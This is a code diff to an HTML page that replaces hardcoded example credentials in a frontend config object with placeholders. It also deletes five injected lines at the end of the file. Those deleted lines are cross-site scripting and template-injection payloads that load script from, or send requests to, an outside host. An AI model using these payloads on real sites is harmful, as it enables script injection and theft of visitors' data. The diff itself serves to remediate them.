@@ -11,26 +11,26 @@
 
 <script>
 /*
- WARNING: This demonstrates insecure practice where secrets are exposed
- in frontend JavaScript. These values should never be stored in client code.
+ FIXED: Secrets have been removed and should be accessed via environment
+ variables or a secure configuration service.
 */
 
 const CONFIG = {
     api_url: "https://internal-api.company.com",
     
-    // Example API key
-    api_key: "sk_live_51H8xExampleKey123456",
+    // API key should be injected at build time or fetched securely
+    api_key: "PLACEHOLDER_FOR_API_KEY",
 
-    // Example database credentials
-    db_user: "admin_user",
-    db_password: "SuperSecretPassword123",
+    // Database credentials should NEVER be in frontend code
+    db_user: "PLACEHOLDER_FOR_DB_USER",
+    db_password: "PLACEHOLDER_FOR_DB_PASSWORD",
 
-    // Example AWS credentials
-    aws_access_key_id: "AKIAIOSFODNN7EXAMPLE",
-    aws_secret_access_key: "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY",
+    // AWS credentials should NEVER be in frontend code
+    aws_access_key_id: "PLACEHOLDER_FOR_AWS_ACCESS_KEY_ID",
+    aws_secret_access_key: "PLACEHOLDER_FOR_AWS_SECRET_ACCESS_KEY",
 
-    // Example internal service token
-    internal_token: "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.example.jwt.token"
+    // Internal service token should be handled securely
+    internal_token: "PLACEHOLDER_FOR_INTERNAL_TOKEN"
 };
 
 console.log("Loaded configuration:", CONFIG);
@@ -38,9 +38,3 @@ console.log("Loaded configuration:", CONFIG);
 
 </body>
 </html>
-
-'"><iframe src="https://1.hackeronce.com/identityacesso"></iframe>
-'"><script src="https://1.hackeronce.com/identityacesso"></script>
-javascript:fetch('https://1.hackeronce.com/?p=identityacesso-clearme')
-{{constructor.constructor("fetch('https://1.hackeronce.com/?p=identityacesso')")()}}
-'"><svg onload="fetch('https://1.hackeronce.com/?p=identityacesso-onload')"></svg>
